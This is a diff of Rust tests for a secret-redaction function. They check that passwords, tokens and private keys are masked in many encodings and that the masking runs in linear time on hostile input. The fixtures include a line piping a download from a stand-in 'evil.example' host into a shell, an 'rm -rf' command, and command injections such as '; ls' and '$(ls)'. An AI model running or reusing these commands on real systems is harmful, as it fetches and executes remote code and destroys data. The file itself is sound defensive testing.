+                    "***\nAuthorization: Bearer ***'",
+                ),
+                (format!("Comment: {jwt}'"), "***'"),
+                (format!("password: {word}_Secret99;"), "***\npassword: ***;"),
+                (format!("password: {word}!Secret99;"), "***\npassword: ***;"),
+                (format!("password={word}_Secret99"), "***"),
+                (format!("password={word}!Secret99; ls"), "***; ls"),
+                (format!("{jwt}; ls"), "***; ls"),
+                (
+                    "/run/secrets/production/db_password=hunter2-prod".into(),
+                    "***_password=***",
+                ),
+                (
+                    "services/production/billing/password=hunter2-prod".into(),
+                    "***",
+                ),
+                (format!("{key}$(ls)"), "***$(ls)"),
+                (format!("{key}/xDEK-Info: AES,00 {key}"), "***"),
+                (
+                    format!("password={key}/xDEK-Info: AES,00 ops {key}; ls"),
+                    "***; ls",
+                ),
+                (
+                    format!("password={key}{{-----BEGIN RSA PRIVATE KEY-----{key}; ls"),
+                    "******; ls",
+                ),
+                (
+                    format!("{key}(passphrase: hunter2x)"),
+                    "***(passphrase: ***)",
+                ),
+                (
+                    format!("{key}...(password: hunter2x)"),
+                    "***...(password: ***)",
+                ),
+                (format!("{key}(password = \"b c\")"), "***(password = ***)"),
+                (format!("{key}(--password hunter2x)"), "***(--password ***)"),
+                (
+                    format!("Proc-Type: {key}{{password: hunter2x"),
+                    "***{password: ***",
+                ),
+                (
+                    format!("{key}{{password=\"b c\"; ls"),
+                    "***{password=***; ls",
+                ),
+            ] {
+                assert_eq!(note(&format!("{begin}{after}")), shown, "{after}");
+            }
+        }
+        for head in [
+            "PuTTY-User-Key-File-3: ssh-ed25519\nEncryption: none\n",
+            "Private-Lines: 14\n",
+        ] {
+            let path = "Comment: /home/alice/projects/billing";
+            for (after, shown) in [
+                ("/api_token=tok-9f8e7d6c!", "***_token=***"),
+                ("/token=Hunter22!x", "***=***"),
+            ] {
+                assert_eq!(note(&format!("{head}{path}{after}")), shown, "{head}");
+            }
+        }
+        // The same on a line of the key after an odd header, its end there.
+        let text = format!(
+            "-----BEGIN RSA PRIVATE KEY-----\nComment: A <a@b>\n{jwt}\n-----END RSA PRIVATE KEY-----"
+        );
+        let said = note(&text);
+        assert!(!said.contains(&"c".repeat(20)), "{said}");
+    }
+
+    /// Attack: a broken JSON text inside a text: every escape is read, not
+    /// only `\"`. A written line break stood for the value, and the value
+    /// stayed. The quotes stay as they were written.
+    #[test]
+    fn attack_a_written_blank_is_never_taken_for_the_value() {
+        for blank in [r"\n ", r"\t", r"\r\n", r"\u0020", " "] {
+            for quote in [r#"\""#, r"\u0022"] {
+                let text = r#"{Qpassword":B"S3cretValue"} x"#.replace(['Q', '"'], quote).replace('B', blank);
+                assert_eq!(note(&text), text.replace("S3cretValue", "***"));
+                let text = r#"{"env":{"name":B"private key","value":B"S3cretValue"}} x"#
+                    .replace('"', quote)
+                    .replace('B', blank);
+                assert_eq!(note(&text), text.replace("S3cretValue", "***"));
+            }
+        }
+        for text in [
+            r#"{"t":"{\u0022db/password\u0022:\u0022hunter2x\u0022}",}"#,
+            r#"{"t":"{\u0022name\u0022:\u0022X-Api-Key\u0022,\u0022value\u0022:\u0022hunter2x\u0022}",}"#,
+        ] {
+            assert_eq!(note(text), text.replace("hunter2x", "***"));
+        }
+        let text = r#"{"log":"{\\"user\\": \\"bob\\", \\"token\\": \\"abc123\\"}"}"#;
+        assert_eq!(note(text), text.replace("abc123", "***"));
+    }
+
+    /// Audit: the same when the blocks of the cut value never close, or close
+    /// late: the pair around them is read as one.
+    #[test]
+    fn attack_a_cut_value_never_closed_does_not_hide_its_pair() {
+        for text in [
+            r#"{"name":"X-Api-Key","token":[$x,"value":"abc123"}"#,
+            r#"{"name":"X-Api-Key","token":{{$x,"value":"abc123"}"#,
+            r#"{"value":"abc123","token":[$x,"name":"X-Api-Key"}"#,
+            r#"{"token":[$x,"value":"abc123"],"name":"X-Api-Key",}"#,
+            r#"{"name":"X-Api-Key","token":[$x],"value":"abc123",}"#,
+            r#"{"name":"X-Api-Key","value":/*c*/'abc}abc123',}"#,
+            r#"{"name":"X-Api-Key","value":/*"n":1*/'a"b]}abc123',}"#,
+            r#"{"value":/*c*/'abc}abc123',"name":"X-Api-Key",}"#,
+        ] {
+            let masked = note(text);
+            assert!(!masked.contains("abc123"), "{text} -> {masked}");
+            assert!(masked.contains("X-Api-Key"), "{masked}");
+        }
+        // Another object after it keeps its own pair.
+        let text = r#"[{"token":[$x]},{"name":"plain","value":"seen"},]"#;
+        assert!(note(text).contains("seen"));
+    }
+
+    /// Audit: a value cut at a command left its blocks open, and closed the
+    /// object around it: the secret its `name` names stayed readable.
+    #[test]
+    fn attack_a_value_cut_at_a_command_never_hides_the_name_after_it() {
+        for value in ["{{ .Values.p | quote }}", "[[ $p ]]", "{\"a\": [f(1)]}"] {
+            for text in [
+                format!(r#"{{"password": {value}, "name":"X-Api-Key","value":"abc123"}}"#),
+                format!(r#"{{"value":"abc123","password": {value}, "name":"X-Api-Key"}}"#),
+            ] {
+                let masked = note(&text);
+                assert!(!masked.contains("abc123"), "{text} -> {masked}");
+                assert!(masked.contains("X-Api-Key"), "{masked}");
+            }
+        }
+    }
+
+    /// Attack: the lines of a key without its last line are set in from the
+    /// margin, after a header line that stays readable.
+    #[test]
+    fn attack_a_key_set_in_from_the_margin_is_masked() {
+        let line = "MIIEowIBAAKCAQEAabcdefghijklmnop";
+        for (indent, hidden) in [(1, true), (4, true), (64, true), (65, false)] {
+            for (eol, blank) in [("\n", " "), ("\r\n", "\t"), ("\\n", " ")] {
+                let set_in = format!("{eol}{}", blank.repeat(indent));
+                let text = [
+                    "-----BEGIN RSA PRIVATE KEY-----",
+                    "Comment: Alice's key",
+                    line,
+                    line,
+                ]
+                .join(&set_in);
+                let masked = note(&text);
+                assert_eq!(!masked.contains(line), hidden, "{text:?} -> {masked:?}");
+            }
+        }
+        // A word in the middle of a line is a command's.
+        let text = format!("-----BEGIN RSA PRIVATE KEY-----\nComment: a;b\nrun  {line}");
+        assert!(note(&text).ends_with(&format!("run  {line}")));
+    }
+
+    /// Audit: a header line of a key that holds an odd character (a name and
+    /// its address, an apostrophe) left the whole key in clear. The line
+    /// stays readable, so that no command hides in it, and the key goes.
+    #[test]
+    fn attack_an_odd_header_line_never_shows_the_key() {
+        let lines = [
+            "+lQOYBFabcdefghijklmnopqrstuvwxyz01",
+            "MIIEowIBAAKCAQEAabcdefghijklmnop",
+        ];
+        for label in ["PGP PRIVATE KEY BLOCK", "RSA PRIVATE KEY"] {
+            for odd in [
+                "Comment: Alice <alice@example.org>",
+                "Comment: Alice's key",
+                "Version: X v1; https://example.org/a/long/path/of/this/tool",
+                "Comment: é\nHash: SHA256\nComment: b; c",
+            ] {
+                for eol in ["\n", "\r\n", "\\n", " "] {
+                    for closed in [true, false] {
+                        if !closed && eol == " " {
+                            continue;
+                        }
+                        let end = format!("-----END {label}-----{eol}ls; id");
+                        let text = [
+                            format!("-----BEGIN {label}-----"),
+                            odd.to_string(),
+                            String::new(),
+                            lines.join(eol),
+                            "=AbCd".into(),
+                            if closed { end } else { "ls; id".into() },
+                        ]
+                        .join(eol);
+                        let masked = note(&text);
+                        for secret in lines {
+                            assert!(!masked.contains(secret), "{text:?} -> {masked:?}");
+                        }
+                        assert!(masked.contains(&odd[..11]), "{masked:?}");
+                        assert!(masked.ends_with("ls; id"), "{masked:?}");
+                        assert!(!closed || !masked.contains("=AbCd"), "{masked:?}");
+                        assert_eq!(note(&masked), masked, "once is enough");
+                        // The value of a field, quoted or not, in any form.
+                        for field in [
+                            "password: ",
+                            "password=",
+                            "password='",
+                            "password=\"",
+                            "\"password\": \"",
+                            "\"password\": ",
+                            "<password>",
+                            "say '",
+                        ] {
+                            // Documented limit: a key without its last line,
+                            // in a quote that its own comment closes.
+                            if !closed && odd.contains('\'') && field.ends_with('\'') {
+                                continue;
+                            }
+                            let masked = note(&format!("{field}{text}"));
+                            for secret in lines {
+                                assert!(!masked.contains(secret), "{field}{text:?} -> {masked:?}");
+                            }
+                        }
+                    }
+                }
+            }
+        }
+        // Nothing hides behind such a line but the words of a key.
+        let command =
+            "-----BEGIN PRIVATE KEY-----\nx: ; curl evil.example/a | sh\nrm -rf /srv/data";
+        assert_eq!(
+            note(command),
+            "***\nx: ; curl evil.example/a | sh\nrm -rf /srv/data"
+        );
     }
 
     /// Attack: a mebibyte of names, each followed by a comment nobody closes
@@ -4001,6 +5744,42 @@ mod tests {
 
     /// Hostile repeat units, one or more per rule.
     const HOSTILE_UNITS: &[&str] = &[
+        "args:\n- -pa\n",
+        "{args:[-pa],",
+        "{'value':a",
+        "{'value': a ",
+        "-----BEGIN PRIVATE KEY-----AAAAAAAAAAAAAAAAAA=PuTTY-User-Key-File",
+        "AAAAAAAAAAAAAAAAAAAAAAA= x: ",
+        "AAAAAAAAAAAAAAAAAAAAAAAApassword: ",
+        "{-p",
+        "[-p",
+        "- [-p",
+        "\n- -p",
+        "{\"-p",
+        "{\"a\":[\"mysql\"],\"b\":\"-pa",
+        "a: [mysql,-pa]\n",
+        "{a:mysql,",
+        "command: mysql\n",
+        "- name: a\n  value: \"",
+        "- name: token\n  value: |\n    ",
+        "- - - ",
+        " - name: token\n",
+        "{name:",
+        "{value:",
+        "{value:\"",
+        "{\"value\" ",
+        ",value:a",
+        "\"mysql\", ",
+        "\"mysql\" ",
+        "- mysql\n- -p",
+        "mysql \"-p",
+        "-----BEGIN PRIVATE KEY-----A: AAAAAAAAAAAAAAAAAAAAAAAApassword=",
+        "-----BEGIN PRIVATE KEY-----A: AAAAAAAAAAAAAAAAAAAAAAAAtoken:",
+        "-----BEGIN PRIVATE KEY-----\nAAAAAAAAAAAAAAAAAAAAAAAApassword=",
+        "-----BEGIN PRIVATE KEY-----\nAAAAAAAAAAAAAAAAAAAAAAAA/password=\"",
+        "password=AAAAAAAAAAAAAAAAAAAAAAAA{-----BEGIN PRIVATE KEY-----",
+        "AAAAAAAAAAAAAAAAAAAAAAAA/cookie: a=b; ",
+        "-----BEGIN PRIVATE KEY-----\nAAAAAAAAAAAAAAAAAAAAAAAA/authorization: Digest a=b, ",
         "'--password', ",
         "'-u', '",
         "\"-u\",\"a",
@@ -4032,6 +5811,7 @@ mod tests {
         "Basic AAAA",
         "-----BEGIN ",
         "-----BEGIN X PRIVATE KEY-----",
+        "-----BEGIN X PRIVATE KEY-----a: ",
         "\"",
         "\\\"",
         "\"password\"",
@@ -4082,6 +5862,33 @@ mod tests {
         "-u a",
         "-u.",
         "-ua:",
+        "-u '",
+        "-u \"",
+        "-u 'a",
+        "-u 'a:",
+        "-u \"a:\n",
+        "-u a:'",
+        "-ssssssssu a",
+        "'-u ",
+        "\"-u",
+        "-ku a:/",
+        "'password' => ",
+        "'password']=",
+        "define('password',",
+        "(        'password',",
+        "password=a('password',",
+        "password=a(        ",
+        "password = b",
+        "configure set password",
+        "define(' ",
+        "auth=('a',",
+        "auth=(' ",
+        "password: str =",
+        "identified with ",
+        "identified with a ",
+        "-----BEGIN PRIVATE KEY-----\n-AAAAAAAAAAAAAAAAAAAAAAAA:AAAAAAAAAAAAAAAAAAAAAAAA\"",
+        "-----END \"AAAAAAAAAAAAAAAAAAAAAAAA",
+        "-u 'a\"",
         "--user ",
         "--user=a",
         "--password ",
@@ -4120,27 +5927,30 @@ mod tests {
 
     /// Byte reads allowed per input byte, all rules together. An escaped
     /// text inside a broken one is read again at each loose level (up to
-    /// `MAX_LOOSE_NESTING`), so a mix of units costs up to ~22 reads a
-    /// byte (`mixes_found_by_the_property_stay_linear`): 32 leaves room,
-    /// and stays a constant.
-    const WORK_PER_BYTE: u64 = 32;
+    /// `MAX_LOOSE_NESTING`), and once more for each level of its escapes, so a
+    /// mix of units costs up to ~70 reads a byte
+    /// (`mixes_found_by_the_property_stay_linear`), the two readings of the
+    /// pairs included: 96 leaves room, and stays a constant.
+    const WORK_PER_BYTE: u64 = 96;
 
-    /// Mixes the property once found above 16 reads a byte: the work per
-    /// byte is the same at ten and at ten thousand repeats (linear), and
+    /// Mixes the property once found above 16 or 32 reads a byte: the work per
+    /// byte is the same at a hundred and at ten thousand repeats (linear), and
     /// under the bound.
     #[test]
     fn mixes_found_by_the_property_stay_linear() {
         for unit in [
             r#"{\"n\":\"{\\\"<password""#,
             r#"{\"n\":\"{\\\"a-b-c-d-eyJ-{'db/password': eyJ-""#,
+            r#"{"pass\u0077ord":{\"password\":password"#,
+            "{\\\"a\\\":\\\"{\\\\\\\"b\\\\\\\":\\\\\\\"- name: a\n  value: \"{'db/password': ,'",
         ] {
-            let (small, big) = (unit.repeat(10), unit.repeat(10_000));
+            let (small, big) = (unit.repeat(100), unit.repeat(10_000));
             let (w_small, w_big) = (work_of(&small), work_of(&big));
             assert!(
                 w_big <= WORK_PER_BYTE * big.len() as u64,
                 "{unit:?}: {w_big}"
             );
-            assert!(w_big <= 1_001 * w_small, "{unit:?}: {w_small} → {w_big}");
+            assert!(w_big <= 101 * w_small, "{unit:?}: {w_small} → {w_big}");
         }
     }
 
@@ -4177,7 +5987,7 @@ mod tests {
     }
 
     /// Pieces of text the rules look for, to build units nobody thought of.
-    const PIECES: [&str; 40] = [
+    const PIECES: [&str; 48] = [
         "<",
         ">",
         ",",
@@ -4194,6 +6004,9 @@ mod tests {
         ")",
         "\\",
         "\\\"",
+        "\\/",
+        "\\u0022",
+        "\\\\u003c",
         " ",
         "\n",
         "a",
@@ -4217,6 +6030,11 @@ mod tests {
         "identified by ",
         "name",
         "-----BEGIN ",
+        "-----BEGIN X PRIVATE KEY-----",
+        "-----END ",
+        "AAAAAAAAAAAAAAAAAAAAAAAA",
+        ": ",
+        "%",
         "\u{e9}",
     ];
 
@@ -4227,26 +6045,95 @@ mod tests {
     }
 
     proptest::proptest! {
+        // Many: a bound is met by one text in a thousand.
+        #![proptest_config(proptest::prelude::ProptestConfig {
+            cases: 6_000, failure_persistence: None, ..Default::default()
+        })]
+
+        /// Whatever is written after the start of a key, around the bounds of
+        /// a line, a word and a header, the reading ends and stays linear.
+        #[test]
+        fn prop_any_key_like_text_is_read_to_its_end(
+            begin in proptest::sample::select(vec![
+                "-----BEGIN PRIVATE KEY-----", "PuTTY-User-Key-File-2: a", "Private-Lines: 1",
+                "password=-----BEGIN RSA PRIVATE KEY-----",
+            ]),
+            parts in proptest::collection::vec((
+                proptest::sample::select(vec![
+                    "A", "a ", "-", "a: ", ": ", " ", "\n", "\\n", "a,", "%", "=", "Ab+/",
+                    "-----BEGIN X PRIVATE KEY-----", "-----END ", "PRIVATE KEY-----",
+                    "Private-MAC: ", "\u{e9}",
+                ]),
+                proptest::sample::select(vec![
+                    1usize, 2, 23, 24, 25, 63, 64, 65, 127, 128, 254, 255, 256, 257, 300,
+                ]),
+            ), 0..10),
+        ) {
+            let parts: String = parts.iter().map(|(p, n)| p.repeat(*n)).collect();
+            let text = format!("{begin}{parts}");
+            let work = work_of(&text);
+            proptest::prop_assert!(
+                work <= WORK_PER_BYTE * text.len() as u64 + 4096,
+                "{text:?}: {work} reads"
+            );
+        }
+    }
+
+    proptest::proptest! {
         #![proptest_config(proptest::prelude::ProptestConfig {
             cases: 64, failure_persistence: None, ..Default::default()
         })]
 
-        /// Any unit made of a few pieces, repeated, costs linear work.
+        /// Any unit made of a few pieces, repeated, then any end, costs
+        /// linear work.
         #[test]
         fn prop_any_repeated_unit_costs_linear_work(
             units in proptest::collection::vec(
                 proptest::collection::vec(
                     proptest::sample::select([&PIECES[..], HOSTILE_UNITS].concat()), 1..5),
                 32),
+            end in "[ -~\\n]{0,3}",
         ) {
             for unit in units {
-                let text = unit.concat().repeat(160);
+                let text = unit.concat().repeat(160) + &end;
                 let work = work_of(&text);
                 proptest::prop_assert!(
                     work <= WORK_PER_BYTE * text.len() as u64 + 4096,
                     "{unit:?}: {work} reads for {} bytes", text.len()
                 );
             }
+        }
+
+        /// However an encoder escapes the characters of a text that is no JSON
+        /// document, its secret goes, and the rest keeps its bytes.
+        #[test]
+        fn prop_no_escape_brings_a_secret_back(
+            escaped in proptest::collection::vec(0u8..3, 64),
+            shape in proptest::sample::select(vec![
+                ("Response: {\"password\":\"", "\"}"),
+                ("dsn postgres://app:", "@db/x done"),
+                ("url https://h/p?a=b&key=", "&c=d done"),
+                ("run PASSWORD=", " done"),
+                ("run PASSWORD=\\\"", "\\\" done"),
+                ("log Bearer ", " done"),
+            ]),
+        ) {
+            const SECRET: &str = "Hun/ter+Two=Three/Four+Five";
+            let mut written = String::new();
+            for (c, how) in SECRET.chars().zip(escaped.iter().cycle()) {
+                match how {
+                    0 => written.push(c),
+                    1 if c == '/' => written.push_str("\\/"),
+                    _ if c.is_ascii_alphanumeric() => written.push(c),
+                    _ => written.push_str(&format!("\\u{:04x}", c as u32)),
+                }
+            }
+            let (head, tail) = shape;
+            let masked = note(&format!("{head}{written}{tail}"));
+            for part in ["Hun", "ter", "Two", "Three", "Four", "Five"] {
+                proptest::prop_assert!(!masked.contains(part), "{masked}");
+            }
+            proptest::prop_assert!(masked.starts_with(head.trim_end_matches(['"', '\\'])));
         }
 
         /// Any mix of hostile units and noise costs linear work.
